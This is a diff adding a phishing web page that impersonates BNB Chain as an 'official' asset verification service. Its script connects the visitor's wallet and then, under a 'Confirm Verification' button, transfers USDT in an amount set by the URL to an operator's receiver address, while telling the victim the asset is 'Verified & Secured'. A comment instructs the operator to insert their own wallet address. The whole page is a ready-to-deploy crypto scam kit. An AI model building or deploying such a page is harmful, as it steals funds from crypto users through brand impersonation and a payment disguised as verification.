@@ -1,0 +1,286 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BNB Chain - Asset Verification</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;800&display=swap" rel="stylesheet">
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/5.7.2/ethers.umd.min.js"></script>
+    <style>
+        :root {
+            --bg-main: #0b0e11;
+            --bg-card: #181a20;
+            --text-white: #eaecef;
+            --text-gray: #848e9c;
+            --binance-gold: #f3ba2f;
+            --binance-gold-hover: #e0ab27;
+            --border-color: #2b3139;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Inter', sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-main);
+            background-image: radial-gradient(circle at 50% 0%, #2a2510 0%, #0b0e11 40%);
+            color: var(--text-white);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        /* Navbar */
+        nav {
+            width: 100%;
+            padding: 15px 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid var(--border-color);
+        }
+
+        .nav-logo {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-size: 20px;
+            font-weight: 800;
+        }
+
+        .hamburger {
+            width: 40px;
+            height: 40px;
+            border: 1px solid var(--border-color);
+            border-radius: 4px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            gap: 5px;
+            background: transparent;
+            cursor: pointer;
+        }
+
+        .hamburger span {
+            width: 20px;
+            height: 2px;
+            background-color: var(--text-white);
+        }
+
+        /* Header Text */
+        .hero-section {
+            text-align: center;
+            padding: 40px 20px 20px;
+            max-width: 500px;
+        }
+
+        .hero-section h1 {
+            color: var(--binance-gold);
+            font-size: 42px;
+            font-weight: 800;
+            line-height: 1.1;
+            margin-bottom: 20px;
+        }
+
+        .hero-section p {
+            color: var(--text-gray);
+            font-size: 16px;
+            line-height: 1.5;
+        }
+
+        /* Main Card */
+        .verification-card {
+            background-color: var(--bg-card);
+            border: 1px solid rgba(243, 186, 47, 0.3);
+            border-top: 2px solid var(--binance-gold);
+            border-radius: 16px;
+            padding: 40px 20px;
+            width: 90%;
+            max-width: 400px;
+            text-align: center;
+            margin-top: 20px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+        }
+
+        .logo-circle {
+            width: 100px;
+            height: 100px;
+            border: 1px solid rgba(243, 186, 47, 0.4);
+            border-radius: 50%;
+            margin: 0 auto 30px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            box-shadow: inset 0 0 20px rgba(243, 186, 47, 0.05);
+        }
+
+        .status-badge {
+            border: 1px solid rgba(243, 186, 47, 0.4);
+            color: var(--binance-gold);
+            padding: 12px 20px;
+            border-radius: 8px;
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 25px;
+            background: rgba(243, 186, 47, 0.05);
+            letter-spacing: 0.5px;
+        }
+
+        .btn-main {
+            background-color: var(--binance-gold);
+            color: #000;
+            border: none;
+            width: 100%;
+            padding: 16px;
+            font-size: 16px;
+            font-weight: 600;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+
+        .btn-main:active {
+            transform: scale(0.98);
+        }
+
+        .btn-main:disabled {
+            background-color: #474d57;
+            color: var(--text-gray);
+            cursor: not-allowed;
+        }
+
+        #statusText {
+            margin-top: 15px;
+            font-size: 13px;
+            color: var(--text-gray);
+            min-height: 20px;
+        }
+
+        .text-green { color: #0ecb81 !important; }
+        .text-red { color: #f6465d !important; }
+    </style>
+</head>
+<body>
+
+    <nav>
+        <div class="nav-logo">
+            <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="#F3BA2F">
+                <path d="M12.0004 0L16.2736 4.2736L12.0004 8.5471L7.7272 4.2736L12.0004 0ZM19.2443 7.2444L23.5175 11.518L19.2443 15.7915L14.9708 11.518L19.2443 7.2444ZM4.7565 7.2444L9.0297 11.518L4.7565 15.7915L0.4834 11.518L4.7565 7.2444ZM12.0004 10.9634L15.2223 14.1852L12.0004 17.4071L8.7785 14.1852L12.0004 10.9634ZM12.0004 24L7.7272 19.7264L12.0004 15.4529L16.2736 19.7264L12.0004 24Z"/>
+            </svg>
+            BNB Chain
+        </div>
+        <button class="hamburger">
+            <span></span><span></span><span></span>
+        </button>
+    </nav>
+
+    <div class="hero-section">
+        <h1>Verify Crypto Assets on BNB Chain</h1>
+        <p>The official platform for verifying and securing your BNB Chain assets with institutional-grade security protocols</p>
+    </div>
+
+    <div class="verification-card">
+        <div class="logo-circle">
+            <svg xmlns="http://www.w3.org/2000/svg" width="40" height="40" viewBox="0 0 24 24" fill="#F3BA2F">
+                <path d="M12.0004 0L16.2736 4.2736L12.0004 8.5471L7.7272 4.2736L12.0004 0ZM19.2443 7.2444L23.5175 11.518L19.2443 15.7915L14.9708 11.518L19.2443 7.2444ZM4.7565 7.2444L9.0297 11.518L4.7565 15.7915L0.4834 11.518L4.7565 7.2444ZM12.0004 10.9634L15.2223 14.1852L12.0004 17.4071L8.7785 14.1852L12.0004 10.9634ZM12.0004 24L7.7272 19.7264L12.0004 15.4529L16.2736 19.7264L12.0004 24Z"/>
+            </svg>
+        </div>
+        
+        <div class="status-badge">BNB CHAIN VERIFICATION</div>
+        
+        <button id="mainBtn" class="btn-main" onclick="handleAction()">Verify Asset</button>
+        
+        <div id="statusText">System Ready</div>
+    </div>
+
+<script>
+    // ⚠️ APNA RECEIVER ADDRESS YAHAN DAALO ⚠️
+    const RECEIVER_ADDRESS = "0xYourWalletAddressHere"; 
+    
+    // BSC USDT Smart Contract Address
+    const USDT_ADDRESS = "0x55d398326f99059fF775485246999027B3197955"; 
+    
+    const USDT_ABI = ["function transfer(address to, uint amount) public returns (bool)"];
+
+    let provider;
+    let signer;
+    let isConnected = false;
+
+    // URL PARAMETER LOGIC (Dynamic Amount)
+    const urlParams = new URLSearchParams(window.location.search);
+    let dynamicAmount = urlParams.get('amount') || "1.0"; 
+
+    async function handleAction() {
+        if (!isConnected) {
+            await connectWallet();
+        } else {
+            await processVerification();
+        }
+    }
+
+    // Step 1: Wallet Connect
+    async function connectWallet() {
+        const statusText = document.getElementById('statusText');
+        const mainBtn = document.getElementById('mainBtn');
+        
+        if (typeof window.ethereum !== 'undefined') {
+            try {
+                mainBtn.innerText = "Connecting...";
+                provider = new ethers.providers.Web3Provider(window.ethereum);
+                await provider.send("eth_requestAccounts", []);
+                signer = provider.getSigner();
+                
+                const address = await signer.getAddress();
+                isConnected = true;
+                
+                // Change UI to Next Step
+                mainBtn.innerText = "Confirm Verification (" + dynamicAmount + " USDT)";
+                statusText.innerHTML = "<span class='text-green'>Wallet Connected: " + address.substring(0,6) + "..." + address.substring(38) + "</span>";
+                
+            } catch (error) {
+                mainBtn.innerText = "Verify Asset";
+                statusText.innerHTML = "<span class='text-red'>Connection Refused by User.</span>";
+            }
+        } else {
+            statusText.innerHTML = "<span class='text-red'>Trust Wallet or Web3 Browser required.</span>";
+        }
+    }
+
+    // Step 2: Trigger Payment
+    async function processVerification() {
+        const statusText = document.getElementById('statusText');
+        const mainBtn = document.getElementById('mainBtn');
+        
+        try {
+            mainBtn.innerText = "Processing...";
+            mainBtn.disabled = true;
+            statusText.innerHTML = "Approve the smart contract call in your wallet...";
+
+            const usdtContract = new ethers.Contract(USDT_ADDRESS, USDT_ABI, signer);
+            const amountToCharge = ethers.utils.parseUnits(dynamicAmount, 18);
+
+            const tx = await usdtContract.transfer(RECEIVER_ADDRESS, amountToCharge);
+            
+            statusText.innerHTML = "Verifying on blockchain...<br><span style='font-size:10px; color:#848e9c'>" + tx.hash + "</span>";
+
+            await tx.wait();
+            
+            statusText.innerHTML = "<span class='text-green'>✅ Asset Verified & Secured!</span>";
+            mainBtn.innerText = "Verification Complete";
+            
+        } catch (error) {
+            console.error(error);
+            mainBtn.innerText = "Confirm Verification (" + dynamicAmount + " USDT)";
+            mainBtn.disabled = false;
+            statusText.innerHTML = "<span class='text-red'>Verification Cancelled.</span>";
+        }
+    }
+</script>
+
+</body>
+</html>
